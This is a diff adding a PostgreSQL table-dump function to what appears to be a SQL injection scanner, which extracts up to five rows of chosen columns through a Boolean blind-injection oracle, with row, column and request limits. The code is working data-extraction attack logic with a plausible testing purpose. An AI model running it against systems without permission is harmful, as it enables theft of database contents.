@@ -2444,6 +2444,100 @@ def dump_mysql_table_data(
     return tuple(rows)
 
 
+
+def dump_postgresql_table_data(
+    url: str, parameter: str, request: Callable[[str], ScannerObservation], *,
+    schema_name: str, table_name: str, columns: tuple[str, ...],
+    boolean_true_suffix: str, boolean_false_suffix: str,
+    baseline: ScannerObservation, max_rows: int = 5,
+    probe_callback: Callable[[dict], None] | None = None,
+) -> tuple[tuple[str, ...], ...]:
+    """Extract a small, explicitly selected PostgreSQL row sample via a verified Boolean oracle."""
+    from swarm.engines.sql.adapters.postgresql import POSTGRESQL_ADAPTER
+
+    if not isinstance(columns, tuple) or not 1 <= len(columns) <= 8:
+        raise ValueError("PostgreSQL dump supports one to eight explicitly selected columns per operation.")
+    if len(set(columns)) != len(columns):
+        raise ValueError("PostgreSQL dump column selection contains duplicates.")
+    if not 1 <= max_rows <= 5:
+        raise ValueError("PostgreSQL dump row limit must be between one and five.")
+    # Validate every identifier before building any SQL expression.
+    POSTGRESQL_ADAPTER.quote_identifier(schema_name)
+    POSTGRESQL_ADAPTER.quote_identifier(table_name)
+    for column in columns:
+        POSTGRESQL_ADAPTER.quote_identifier(column)
+
+    pairs = parse_qsl(urlsplit(url).query, keep_blank_values=True, max_num_fields=256)
+    selected = next((value for name, value in pairs if name == parameter), None)
+    if selected is None:
+        raise ValueError("Selected parameter is absent from URL.")
+    context = classify_parameter_context(parameter, selected)
+    budget = 7000
+    used = [0]
+
+    def bounded_request(candidate_url: str) -> ScannerObservation:
+        if used[0] >= budget:
+            raise ValueError("PostgreSQL dump request budget exhausted.")
+        used[0] += 1
+        return request(candidate_url)
+
+    def report(value: str, repetition: int, observation: ScannerObservation,
+               oracle_class: str = "UNKNOWN_CLASS") -> None:
+        if probe_callback is None:
+            return
+        outcome, reason, _ = _probe_characteristics(observation, value)
+        probe_callback({
+            "phase": "probe", "technique": "dump", "repetition": repetition,
+            "status": observation.status_code, "duration_ms": observation.duration_ms,
+            "response_bytes": observation.response_bytes, "outcome": outcome,
+            "failure_reason": reason[:240], "oracle_class": oracle_class,
+        })
+
+    predicate, scalar = _generic_boolean_scalar_extractor(
+        url, parameter, selected, context, bounded_request, report, baseline,
+        boolean_true_suffix, boolean_false_suffix, request_budget=budget,
+    )
+
+    rows: list[tuple[str, ...]] = []
+    for offset in range(max_rows):
+        marker_expr = (
+            "(SELECT 'R' FROM " + POSTGRESQL_ADAPTER.quote_identifier(schema_name)
+            + "." + POSTGRESQL_ADAPTER.quote_identifier(table_name)
+            + " ORDER BY ctid LIMIT 1 OFFSET " + str(offset) + ")"
+        )
+        marker_a = scalar(marker_expr, 1, "LENGTH", "SUBSTRING")
+        marker_b = scalar(marker_expr, 1, "LENGTH", "SUBSTRING")
+        if marker_a != marker_b:
+            raise ValueError("PostgreSQL dump row-presence check was not repeatable.")
+        if marker_a == "":
+            break
+        if marker_a != "R":
+            raise ValueError("PostgreSQL dump returned an invalid row-presence marker.")
+
+        row: list[str] = []
+        for column in columns:
+            expression = POSTGRESQL_ADAPTER.dump_cell_expression(
+                schema_name, table_name, column, offset
+            )
+            first = scalar(expression, 1024, "LENGTH", "SUBSTRING")
+            second = scalar(expression, 1024, "LENGTH", "SUBSTRING")
+            if first != second:
+                raise ValueError("PostgreSQL dump cell was not repeatable; no result was accepted.")
+            if first == "N":
+                row.append("[NULL]")
+            elif first.startswith("V") and re.fullmatch(r"(?:[0-9a-fA-F]{2})*", first[1:]):
+                try:
+                    row.append(bytes.fromhex(first[1:]).decode("utf-8"))
+                except UnicodeDecodeError as exc:
+                    raise ValueError("PostgreSQL text cell was not valid UTF-8.") from exc
+            elif first.startswith("B") and re.fullmatch(r"(?:[0-9a-fA-F]{2})*", first[1:]):
+                row.append("0x" + first[1:].upper())
+            else:
+                raise ValueError("PostgreSQL dump returned malformed cell metadata.")
+        rows.append(tuple(row))
+    return tuple(rows)
+
+
 def assess_post_parameter(
     url: str,
     parameter: str,
